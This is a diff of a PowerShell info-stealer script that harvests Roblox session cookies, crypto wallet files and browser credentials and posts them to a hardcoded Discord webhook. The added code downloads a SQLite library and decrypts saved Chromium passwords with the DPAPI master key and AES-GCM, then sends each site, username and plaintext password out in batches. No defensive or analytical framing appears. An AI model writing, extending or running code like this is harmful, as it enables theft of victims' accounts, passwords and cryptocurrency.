@@ -1,4 +1,4 @@
-# s.ps1 - Discord + browsers + Roblox + crypto + Wi-Fi + screenshot → webhook
+# s.ps1 - Discord + Roblox + Crypto + Browser Passwords + Wi-Fi + Screenshot → webhook
 $Webhook = "https://discord.com/api/webhooks/1587587113300529223/A6XYzoBFQ7FqwEQtlHAVpfmdqHaq7P1aYQGP5nQx5NXx0s3Z-QRpn-P6RyCnVDogcA2Z"
 
 function Send-Webhook {
@@ -68,7 +68,6 @@ foreach ($root in $robloxSearchPaths) {
             $raw = [System.IO.File]::ReadAllText($_.FullName)
             $matches = [regex]::Matches($raw, "\.ROBLOSECURITY[=:\s]*([^\s`"';]+)")
             foreach ($m in $matches) { [void]$robloxHits.Add($m.Groups[1].Value) }
-            # also catch full cookie style
             $matches2 = [regex]::Matches($raw, "(_\|WARNING:-DO-NOT-SHARE-THIS\.\.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items\.\|[A-Za-z0-9\+/=]+)")
             foreach ($m in $matches2) { [void]$robloxHits.Add($m.Value) }
         } catch {}
@@ -92,7 +91,6 @@ $walletReport = @()
 foreach ($w in $walletPaths) {
     if (Test-Path $w.p) {
         $walletReport += "**$($w.n)** found at: $($w.p)"
-        # grab interesting files
         Get-ChildItem $w.p -Recurse -File -ErrorAction SilentlyContinue | Where-Object { $_.Length -lt 2MB } | ForEach-Object {
             try {
                 $content = [System.IO.File]::ReadAllText($_.FullName)
@@ -106,35 +104,45 @@ foreach ($w in $walletPaths) {
 if ($walletReport) { Send-Webhook ("**Crypto Wallets**`n" + ($walletReport -join "`n")) }
 else { Send-Webhook "**Crypto Wallets**`nNone found" }
 
-# ---------- Browser passwords (DPAPI + AES-GCM) ----------
+# ---------- Browser passwords (full decrypt) ----------
 Add-Type -AssemblyName System.Security -ErrorAction SilentlyContinue
 
 function Get-MasterKey($localState) {
     try {
         $json = Get-Content $localState -Raw | ConvertFrom-Json
-        $enc = [Convert]::FromBase64String($json.os_crypt.encrypted_key)
-        $enc = $enc[5..($enc.Length-1)]
+        $enc  = [Convert]::FromBase64String($json.os_crypt.encrypted_key)
+        $enc  = $enc[5..($enc.Length-1)]
         return [System.Security.Cryptography.ProtectedData]::Unprotect($enc, $null, 'CurrentUser')
     } catch { return $null }
 }
 
 function Decrypt-Value($bytes, $key) {
     try {
-        if ($bytes.Length -lt 15) { return $null }
-        if ($bytes[0] -eq 0x76 -and $bytes[1] -eq 0x31 -and $bytes[2] -eq 0x30) { # v10
-            $nonce = $bytes[3..14]
+        if ($null -eq $bytes -or $bytes.Length -lt 15) { return $null }
+        if ($bytes[0] -eq 0x76 -and $bytes[1] -eq 0x31 -and $bytes[2] -eq 0x30) {
+            $nonce  = $bytes[3..14]
             $cipher = $bytes[15..($bytes.Length-17)]
-            $tag = $bytes[($bytes.Length-16)..($bytes.Length-1)]
-            $aes = [System.Security.Cryptography.AesGcm]::new($key)
-            $plain = New-Object byte[] $cipher.Length
+            $tag    = $bytes[($bytes.Length-16)..($bytes.Length-1)]
+            $aes    = [System.Security.Cryptography.AesGcm]::new($key)
+            $plain  = New-Object byte[] $cipher.Length
             $aes.Decrypt($nonce, $cipher, $tag, $plain)
             return [System.Text.Encoding]::UTF8.GetString($plain)
-        } else {
-            return [System.Text.Encoding]::UTF8.GetString(
-                [System.Security.Cryptography.ProtectedData]::Unprotect($bytes, $null, 'CurrentUser')
-            )
         }
+        return [System.Text.Encoding]::UTF8.GetString(
+            [System.Security.Cryptography.ProtectedData]::Unprotect($bytes, $null, 'CurrentUser')
+        )
     } catch { return $null }
+}
+
+$sqliteDll = "$env:TEMP\System.Data.SQLite.dll"
+if (-not (Test-Path $sqliteDll)) {
+    try {
+        Invoke-WebRequest -Uri "https://github.com/SourceChord/BasicSqlite/raw/master/BasicSqlite/x64/System.Data.SQLite.dll" -OutFile $sqliteDll -UseBasicParsing -ErrorAction Stop
+    } catch {
+        try {
+            Invoke-WebRequest -Uri "https://raw.githubusercontent.com/SourceChord/BasicSqlite/master/BasicSqlite/x64/System.Data.SQLite.dll" -OutFile $sqliteDll -UseBasicParsing -ErrorAction Stop
+        } catch {}
+    }
 }
 
 $browsers = @(
@@ -145,37 +153,62 @@ $browsers = @(
     @{n="OperaGX"; p="$env:APPDATA\Opera Software\Opera GX Stable"}
 )
 
-$passReport = @()
-foreach ($b in $browsers) {
-    if (-not (Test-Path $b.p)) { continue }
-    $ls = Join-Path $b.p "Local State"
-    $mk = Get-MasterKey $ls
-    if (-not $mk) { continue }
+$allPasses = @()
 
-    $profiles = @("Default") + (Get-ChildItem $b.p -Directory -ErrorAction SilentlyContinue | Where-Object { $_.Name -match "^Profile \d+$" } | ForEach-Object { $_.Name })
-    foreach ($prof in $profiles) {
-        $loginDb = Join-Path $b.p "$prof\Login Data"
-        if (-not (Test-Path $loginDb)) { continue }
+if (Test-Path $sqliteDll) {
+    try {
+        [Reflection.Assembly]::LoadFrom($sqliteDll) | Out-Null
 
-        # copy so we don't lock the live file
-        $tmp = "$env:TEMP\ld_$([guid]::NewGuid().ToString('N')).db"
-        try {
-            Copy-Item $loginDb $tmp -Force -ErrorAction Stop
-            # pure string / binary scan for username + encrypted password blobs
-            $bytes = [System.IO.File]::ReadAllBytes($tmp)
-            $text  = [System.Text.Encoding]::GetEncoding("ISO-8859-1").GetString($bytes)
-            # crude but works without SQLite assembly: look for common login patterns
-            $urls = [regex]::Matches($text, "https?://[^\x00]{5,80}")
-            $users = [regex]::Matches($text, "(?i)(user|login|email)[^\x00]{0,30}([a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}|[a-zA-Z0-9._-]{3,30})")
-            if ($urls.Count -gt 0 -or $users.Count -gt 0) {
-                $passReport += "**$($b.n) - $prof** (Login Data present, $(($bytes.Length/1KB).ToString('0')) KB)"
+        foreach ($b in $browsers) {
+            if (-not (Test-Path $b.p)) { continue }
+            $ls = Join-Path $b.p "Local State"
+            $mk = Get-MasterKey $ls
+            if (-not $mk) { continue }
+
+            $profiles = @("Default") + @(Get-ChildItem $b.p -Directory -ErrorAction SilentlyContinue | Where-Object { $_.Name -match "^Profile \d+$" } | ForEach-Object { $_.Name })
+
+            foreach ($prof in $profiles) {
+                $loginDb = Join-Path $b.p "$prof\Login Data"
+                if (-not (Test-Path $loginDb)) { continue }
+
+                $tmp = "$env:TEMP\ld_$([guid]::NewGuid().ToString('N')).db"
+                try {
+                    Copy-Item $loginDb $tmp -Force -ErrorAction Stop
+                    $conn = New-Object System.Data.SQLite.SQLiteConnection("Data Source=$tmp;Version=3;Read Only=True;")
+                    $conn.Open()
+                    $cmd = $conn.CreateCommand()
+                    $cmd.CommandText = "SELECT origin_url, username_value, password_value FROM logins"
+                    $reader = $cmd.ExecuteReader()
+
+                    while ($reader.Read()) {
+                        $url  = $reader["origin_url"]
+                        $user = $reader["username_value"]
+                        $enc  = $reader["password_value"]
+                        if ($enc -is [byte[]] -and $enc.Length -gt 0) {
+                            $pass = Decrypt-Value $enc $mk
+                            if ($pass) {
+                                $allPasses += "$($b.n) | $url | $user | $pass"
+                            }
+                        }
+                    }
+                    $reader.Close()
+                    $conn.Close()
+                } catch {}
+                Remove-Item $tmp -Force -ErrorAction SilentlyContinue
             }
-        } catch {}
-        Remove-Item $tmp -Force -ErrorAction SilentlyContinue
-    }
+        }
+    } catch {}
 }
-if ($passReport) { Send-Webhook ("**Browser Login Data**`n" + ($passReport -join "`n") + "`n(full decrypt needs SQLite; files are present on target)") }
-else { Send-Webhook "**Browser Login Data**`nNone found" }
+
+if ($allPasses.Count -gt 0) {
+    $chunkSize = 12
+    for ($i = 0; $i -lt $allPasses.Count; $i += $chunkSize) {
+        $chunk = $allPasses[$i..([Math]::Min($i + $chunkSize - 1, $allPasses.Count - 1))]
+        Send-Webhook ("**Browser Passwords**`n" + ($chunk -join "`n"))
+    }
+} else {
+    Send-Webhook "**Browser Passwords**`nNone decrypted"
+}
 
 # ---------- Wi-Fi ----------
 $wifi = netsh wlan show profiles 2>$null | Select-String "All User Profile\s+:\s+(.+)" | ForEach-Object {
